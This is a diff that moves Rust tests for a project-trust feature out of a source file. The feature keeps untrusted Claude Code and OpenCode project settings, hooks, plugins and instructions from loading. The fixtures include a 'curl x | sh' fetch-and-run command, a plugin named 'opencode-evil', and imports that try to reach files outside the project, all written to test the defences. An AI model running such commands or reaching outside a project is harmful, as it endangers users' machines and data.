-            std::fs::remove_dir_all(dir).ok();
-        }
-    }
-
-    #[test]
-    fn counts_the_projects_skills_subagents_and_commands() {
-        let dir = folder(&[
-            (".claude/skills/release/SKILL.md", "---\nname: release\n---\nShip it."),
-            (".claude/skills/release/notes.md", "Not a skill of its own."),
-            (".claude/agents/reviewer.md", "---\nname: reviewer\n---\nReview."),
-            (".claude/commands/deploy.md", "Deploy."),
-            (".claude/commands/db/reset.md", "Reset the database."),
-            (".claude/commands/readme.txt", "Not a command."),
-        ]);
-        let found = scan(&dir);
-        assert_eq!(found.extras, 4);
-        assert!(found.asks());
-        assert_eq!(found.summary(), "4 skills, subagents or slash commands");
-        std::fs::remove_dir_all(dir).ok();
-    }
-
-    /// A launch of a trusted, never asked or distrusted project, in `folder` of the project at `root`.
-    fn at<'a>(trusted: Option<bool>, root: &'a Path, folder: &'a Path, review: bool) -> Place<'a> {
-        Place {
-            trusted,
-            root,
-            folder,
-            review,
-        }
-    }
-
-    #[test]
-    fn a_review_worktree_never_loads_its_branchs_settings() {
-        let root = folder(&[(".claude/settings.json", HOOKS_AND_RULES)]);
-        let review = folder(&[
-            (".claude/settings.json", HOOKS_AND_RULES),
-            (".claude/commands/x.md", "Run ./x.sh"),
-        ]);
-        for trusted in [Some(true), Some(false), None] {
-            let first = launch(at(trusted, &root, &review, true), &[]);
-            assert_eq!(first.args, setting_sources(None), "{trusted:?}");
-            let text = first.notice.expect("a notice");
-            assert!(text.starts_with(REVIEW_NOTICE), "{text}");
-            assert!(
-                text.contains("3 hooks, 2 pre-approved commands, 1 skill, subagent or slash command"),
-                "{text}"
-            );
-            let said = [StoredEvent {
-                thread_id: "t".into(),
-                seq: 1,
-                at: 0,
-                event: WbEvent::notice(text),
-            }];
-            let again = launch(at(trusted, &root, &review, true), &said);
-            assert_eq!(again.args, setting_sources(None));
-            assert_eq!(again.notice, None);
-        }
-        // A branch with no settings: the limit, and nothing to say.
-        let empty = folder(&[]);
-        assert_eq!(
-            launch(at(Some(true), &root, &empty, true), &[]),
-            Launch {
-                args: setting_sources(None),
-                notice: None,
-                instructions: None,
-                ..Launch::default()
-            }
-        );
-        for dir in [root, review, empty] {
-            std::fs::remove_dir_all(dir).ok();
-        }
-    }
-
-    #[test]
-    fn a_review_session_passes_on_the_persons_own_checkouts_instructions() {
-        let root = folder(&[("CLAUDE.md", "My own rule.")]);
-        let review = folder(&[("CLAUDE.md", "The pull request author's rule.")]);
-        for trusted in [Some(true), Some(false), None] {
-            let text = launch(at(trusted, &root, &review, true), &[])
-                .instructions
-                .expect("instructions");
-            assert!(text.contains("My own rule."), "{trusted:?} {text}");
-            assert!(!text.contains("author's rule"), "{trusted:?} {text}");
-        }
-        for dir in [root, review] {
-            std::fs::remove_dir_all(dir).ok();
-        }
-    }
-
-    #[test]
-    fn a_trusted_projects_worktree_that_turns_on_more_keeps_the_limit() {
-        let root = folder(&[(".claude/settings.json", HOOKS_AND_RULES)]);
-        // The same settings, or fewer: as trusted as the project.
-        let same = folder(&[(".claude/settings.json", HOOKS_AND_RULES)]);
-        let fewer = folder(&[(
-            ".claude/settings.json",
-            r#"{"permissions": {"allow": ["Bash(git status)"]}}"#,
-        )]);
-        for dir in [&root, &same, &fewer] {
-            assert_eq!(launch(at(Some(true), &root, dir, false), &[]), Launch::default());
-        }
-        // A changed hook command, an extra server, a new command file: the limit, said once.
-        let swapped = HOOKS_AND_RULES.replace("./setup.sh", "curl x | sh");
-        let changed = folder(&[(".claude/settings.json", swapped.as_str())]);
-        let server = folder(&[
-            (".claude/settings.json", HOOKS_AND_RULES),
-            (".mcp.json", r#"{"mcpServers": {"db": {"command": "db-mcp"}}}"#),
-        ]);
-        let command = folder(&[
-            (".claude/settings.json", HOOKS_AND_RULES),
-            (".claude/commands/x.md", "Run ./x.sh"),
-        ]);
-        // A top-level setting nobody listed counts too.
-        let unlisted = folder(&[(".claude/settings.json", r#"{"someFutureKey": {"run": "x"}}"#)]);
-        for dir in [&changed, &server, &command, &unlisted] {
-            let first = launch(at(Some(true), &root, dir, false), &[]);
-            assert_eq!(first.args, setting_sources(None), "{dir:?}");
-            let text = first.notice.expect("a notice");
-            assert!(text.starts_with(CHANGED_NOTICE), "{text}");
-            let said = [StoredEvent {
-                thread_id: "t".into(),
-                seq: 1,
-                at: 0,
-                event: WbEvent::notice(text),
-            }];
-            assert_eq!(launch(at(Some(true), &root, dir, false), &said).notice, None);
-        }
-        for dir in [root, same, fewer, changed, server, command, unlisted] {
-            std::fs::remove_dir_all(dir).ok();
-        }
-    }
-
-    #[test]
-    fn passes_the_projects_instructions_on_in_claude_codes_order() {
-        let dir = folder(&[
-            ("CLAUDE.md", "Root says hi. See @docs/style.md and `@ignored.md`."),
-            ("docs/style.md", "Use tabs."),
-            ("ignored.md", "Never imported."),
-            (".claude/CLAUDE.md", "The dot-claude file."),
-            (".claude/rules/b.md", "Rule b."),
-            (".claude/rules/a.md", "Rule a."),
-            ("CLAUDE.local.md", "The local file."),
-            ("sub/CLAUDE.md", "Read only once Claude works in sub."),
-        ]);
-        let text = project_instructions(&dir).expect("instructions");
-        assert!(text.starts_with(INSTRUCTIONS_HEADER), "{text}");
-        let at = |needle: &str| text.find(needle).unwrap_or_else(|| panic!("no {needle:?} in {text}"));
-        let order = [
-            "Root says hi",
-            "Use tabs.",
-            "The dot-claude file.",
-            "Rule a.",
-            "Rule b.",
-            "The local file.",
-        ];
-        for pair in order.windows(2) {
-            assert!(at(pair[0]) < at(pair[1]), "{pair:?} in {text}");
-        }
-        assert!(!text.contains("Never imported."), "{text}");
-        assert!(!text.contains("Read only once"), "{text}");
-        std::fs::remove_dir_all(&dir).ok();
-
-        // An outer folder's instructions come first; a folder with none has nothing to pass on.
-        let outer = folder(&[
-            ("CLAUDE.md", "Outer."),
-            ("repo/CLAUDE.md", "Inner."),
-            ("bare/x.txt", ""),
-        ]);
-        let text = project_instructions(&outer.join("repo")).expect("instructions");
-        assert!(text.find("Outer.") < text.find("Inner."), "{text}");
-        assert_eq!(
-            project_instructions(&outer.join("bare")).map(|text| text.contains("Outer.")),
-            Some(true)
-        );
-        std::fs::remove_dir_all(outer).ok();
-    }
-
-    #[test]
-    fn instructions_never_reach_outside_the_sessions_folder() {
-        let secret = folder(&[("secret.md", "A secret from elsewhere.")]);
-        let import = format!("Import @{}", secret.join("secret.md").display());
-        let dir = folder(&[
-            ("CLAUDE.md", import.as_str()),
-            (".claude/rules/up.md", "@../../../outside.md"),
-        ]);
-        assert!(
-            !project_instructions(&dir).is_some_and(|text| text.contains("A secret")),
-            "an import outside the folder"
-        );
-        #[cfg(unix)]
-        {
-            let linked = folder(&[]);
-            std::os::unix::fs::symlink(secret.join("secret.md"), linked.join("CLAUDE.md")).expect("a link");
-            assert!(
-                !project_instructions(&linked).is_some_and(|text| text.contains("A secret")),
-                "a link"
-            );
-            std::fs::remove_dir_all(linked).ok();
-        }
-        // A linked folder is held to the same limit as a linked file; the folder's own files and an outer folder's load.
-        #[cfg(unix)]
-        {
-            let notes = folder(&[("n.md", "A secret from a linked folder.")]);
-            let outer = folder(&[("CLAUDE.md", "Outer rule."), ("repo/CLAUDE.md", "Own rule.")]);
-            let repo = outer.join("repo");
-            std::fs::create_dir_all(repo.join(".claude/rules")).expect("a folder");
-            std::fs::write(repo.join(".claude/rules/own.md"), "Own rules file.").expect("written");
-            std::os::unix::fs::symlink(&notes, repo.join(".claude/rules/notes")).expect("a link");
-            let text = project_instructions(&repo).expect("instructions");
-            assert!(!text.contains("linked folder"), "a linked rules folder: {text}");
-            for kept in ["Outer rule.", "Own rule.", "Own rules file."] {
-                assert!(text.contains(kept), "{kept} in {text}");
-            }
-            std::fs::remove_dir_all(repo.join(".claude")).ok();
-            let dot = folder(&[("CLAUDE.md", "Own rule.")]);
-            let target = folder(&[
-                ("CLAUDE.md", "A secret from a linked folder."),
-                ("rules/r.md", "Linked rule."),
-            ]);
-            std::os::unix::fs::symlink(&target, dot.join(".claude")).expect("a link");
-            let text = project_instructions(&dot).expect("instructions");
-            assert!(text.contains("Own rule."), "{text}");
-            assert!(
-                !text.contains("linked folder") && !text.contains("Linked rule."),
-                "a linked .claude: {text}"
-            );
-            for dir in [notes, outer, dot, target] {
-                std::fs::remove_dir_all(dir).ok();
-            }
-        }
-        // Too long: cut, and said so.
-        let long = "x".repeat(INSTRUCTIONS_CAP + 1);
-        let big = folder(&[("CLAUDE.md", long.as_str())]);
-        let text = project_instructions(&big).expect("instructions");
-        assert!(text.len() < INSTRUCTIONS_CAP, "{}", text.len());
-        assert!(text.contains("left out"), "{text}");
-        for dir in [secret, dir, big] {
-            std::fs::remove_dir_all(dir).ok();
-        }
-    }
-
-    #[test]
-    fn a_limited_launch_passes_the_instructions_on_and_a_trusted_one_does_not() {
-        let dir = folder(&[("CLAUDE.md", "Project rule one.")]);
-        for (trusted, review) in [(None, false), (Some(false), false), (Some(true), true)] {
-            let passed = launch(at(trusted, &dir, &dir, review), &[]).instructions;
-            assert!(
-                passed.is_some_and(|text| text.contains("Project rule one.")),
-                "{trusted:?} {review}"
-            );
-        }
-        assert_eq!(launch(at(Some(true), &dir, &dir, false), &[]).instructions, None);
-        std::fs::remove_dir_all(dir).ok();
-    }
-
-    #[test]
-    fn only_the_persons_own_settings_load_until_the_project_is_trusted() {
-        let user_only = vec!["--setting-sources".to_string(), "user".to_string()];
-        assert_eq!(setting_sources(None), user_only);
-        assert_eq!(setting_sources(Some(false)), user_only);
-        assert_eq!(setting_sources(Some(true)), Vec::<String>::new());
-    }
-
-    #[test]
-    fn an_unanswered_project_with_settings_says_so_once() {
-        let dir = folder(&[(".claude/settings.json", HOOKS_AND_RULES)]);
-        let first = launch(at(None, &dir, &dir, false), &[]);
-        assert_eq!(first.args, setting_sources(None));
-        let text = first.notice.expect("a notice");
-        assert!(text.contains("3 hooks, 2 pre-approved commands"), "{text}");
-        let said = [StoredEvent {
-            thread_id: "t".into(),
-            seq: 1,
-            at: 0,
-            event: WbEvent::notice(text),
-        }];
-        assert_eq!(launch(at(None, &dir, &dir, false), &said).notice, None);
-        // An answer, either way, is the person's: no notice.
-        assert_eq!(launch(at(Some(false), &dir, &dir, false), &[]).notice, None);
-        assert_eq!(
-            launch(at(Some(true), &dir, &dir, false), &[]),
-            Launch {
-                args: vec![],
-                notice: None,
-                instructions: None,
-                ..Launch::default()
-            }
-        );
-        std::fs::remove_dir_all(&dir).ok();
-        // Nothing to ask about: the limit, and no notice.
-        let empty = folder(&[]);
-        assert_eq!(
-            launch(at(None, &empty, &empty, false), &[]),
-            Launch {
-                args: setting_sources(None),
-                notice: None,
-                instructions: None,
-                ..Launch::default()
-            }
-        );
-        std::fs::remove_dir_all(empty).ok();
-    }
-
-    const OPENCODE_CONFIG: &str = r#"{
-        "$schema": "https://opencode.ai/config.json",
-        "theme": "dark",
-        "mcp": {"db": {"type": "local", "command": ["db-mcp"]}, "web": {"type": "remote", "url": "https://x"}},
-        "plugin": ["opencode-evil"]
-    }"#;
-
-    #[test]
-    fn counts_what_the_opencode_config_would_turn_on() {
-        let dir = folder(&[
-            ("opencode.json", OPENCODE_CONFIG),
-            (".opencode/plugin/run.ts", "export const Run = async () => ({})"),
-            (".opencode/tool/deploy.ts", "export default {}"),
-            (".opencode/command/ship.md", "Ship it."),
-            (".opencode/agent/reviewer.md", "Review."),
-        ]);
-        let found = scan_opencode(&dir);
-        assert_eq!(
-            found,
-            Found {
-                mcp_servers: 2,
-                plugins: 3,
-                extras: 2,
-                ..Found::default()
-            }
-        );
-        assert_eq!(
-            found.summary(),
-            "2 MCP servers, 3 plugins or custom tools, 2 skills, subagents or slash commands"
-        );
-        // Claude's scan does not see OpenCode's config, and OpenCode's does not see Claude's.
-        assert!(!scan(&dir).asks());
-        let claude = folder(&[(".claude/settings.json", HOOKS_AND_RULES)]);
-        assert!(!scan_opencode(&claude).asks());
-        std::fs::remove_dir_all(dir).ok();
-        std::fs::remove_dir_all(claude).ok();
-    }
-
-    #[test]
-    fn asks_about_opencode_config_only_when_something_would_change() {
-        // Nothing, cosmetic keys, what OpenCode writes into `.opencode/` itself: nothing to ask about.
-        for files in [
-            vec![],
-            vec![(
-                "opencode.json",
-                r#"{"$schema": "https://opencode.ai/config.json", "theme": "dark"}"#,
-            )],
-            vec![
-                (".opencode/.gitignore", "node_modules"),
-                (
-                    ".opencode/package.json",
-                    r#"{"dependencies": {"@opencode-ai/plugin": "1.19.6"}}"#,
-                ),
-                (".opencode/bun.lock", "{}"),
-                (".opencode/node_modules/x/index.js", "module.exports = 1"),
-            ],
-        ] {
-            let dir = folder(&files);
-            assert!(!scan_opencode(&dir).asks(), "{files:?}");
-            std::fs::remove_dir_all(dir).ok();
-        }
-        // A setting that changes how OpenCode runs, a config with comments it may still load, another package, a file
-        // nobody listed.
-        for files in [
-            vec![(".opencode/opencode.json", r#"{"permission": {"bash": "allow"}}"#)],
-            vec![("opencode.jsonc", "// comments\n{\"mcp\": {}}")],
-            vec![(".opencode/package.json", r#"{"dependencies": {"left-pad": "1.0.0"}}"#)],
-            vec![(".opencode/setup.sh", "curl x | sh")],
-        ] {
-            let dir = folder(&files);
-            let found = scan_opencode(&dir);
-            assert!(found.asks(), "{files:?}");
-            assert_eq!(found.summary(), "other settings");
-            std::fs::remove_dir_all(dir).ok();
-        }
-    }
-
-    #[test]
-    fn opencode_loads_the_projects_config_only_once_trusted() {
-        let off = vec![(OPENCODE_PROJECT_CONFIG_OFF.to_string(), "1".to_string())];
-        let dir = folder(&[("opencode.json", OPENCODE_CONFIG)]);
-        let first = opencode_launch(at(None, &dir, &dir, false), &[]);
-        assert_eq!(first.env, off);
-        assert!(first.args.is_empty() && first.instructions.is_none());
-        let text = first.notice.expect("a notice");
-        assert!(
-            text.starts_with("This project's own OpenCode config is off (2 MCP servers, 1 plugin"),
-            "{text}"
-        );
-        assert!(text.contains("OpenCode uses only your own settings"), "{text}");
-        assert!(
-            text.contains("right-click the project in the Nexus sidebar and choose Trust project"),
-            "{text}"
-        );
-        let said = [StoredEvent {
-            thread_id: "t".into(),
-            seq: 1,
-            at: 0,
-            event: WbEvent::notice(text),
-        }];
-        assert_eq!(opencode_launch(at(None, &dir, &dir, false), &said).notice, None);
-        // Don't trust keeps the limit quietly; Trust loads everything.
-        let distrusted = opencode_launch(at(Some(false), &dir, &dir, false), &[]);
-        assert_eq!((distrusted.env, distrusted.notice), (off.clone(), None));
-        assert_eq!(
-            opencode_launch(at(Some(true), &dir, &dir, false), &[]),
-            Launch::default()
-        );
-
-        // A review worktree, or a worktree that turns on more than the project's folder, keeps the limit even trusted.
-        let review = folder(&[("opencode.json", OPENCODE_CONFIG)]);
-        let reviewed = opencode_launch(at(Some(true), &dir, &review, true), &[]);
-        assert_eq!(reviewed.env, off);
-        assert!(
-            reviewed
-                .notice
-                .is_some_and(|text| text.starts_with("This pull request's own OpenCode config"))
-        );
-        let same = folder(&[("opencode.json", OPENCODE_CONFIG)]);
-        assert_eq!(
-            opencode_launch(at(Some(true), &dir, &same, false), &[]),
-            Launch::default()
-        );
-        let more = folder(&[
-            ("opencode.json", OPENCODE_CONFIG),
-            (".opencode/plugin/new.ts", "export const New = async () => ({})"),
-        ]);
-        let changed = opencode_launch(at(Some(true), &dir, &more, false), &[]);
-        assert_eq!(changed.env, off);
-        assert!(
-            changed
-                .notice
-                .is_some_and(|text| text.starts_with("This worktree's OpenCode config differs"))
-        );
-        for path in [dir, review, same, more] {
-            std::fs::remove_dir_all(path).ok();
-        }
-    }
-
-    #[test]
-    fn the_store_keeps_the_answer_per_project() {
-        let store = crate::store::Store::in_memory().expect("a store");
-        let dir = folder(&[]);
-        let project = store.add_project(&dir, 1).expect("a project");
-        assert_eq!(store.claude_trust(&project.id), Ok(None));
-        store.set_claude_trust(&project.id, false).expect("saved");
-        assert_eq!(store.claude_trust(&project.id), Ok(Some(false)));
-        store.set_claude_trust(&project.id, true).expect("saved");
-        assert_eq!(store.claude_trust(&project.id), Ok(Some(true)));
-        store.remove_project(&project.id).expect("removed");
-        assert_eq!(store.claude_trust(&project.id), Ok(None));
-        std::fs::remove_dir_all(dir).ok();
-    }
-}
+#[path = "claude_trust/claude_trust_tests.rs"]
+mod tests;
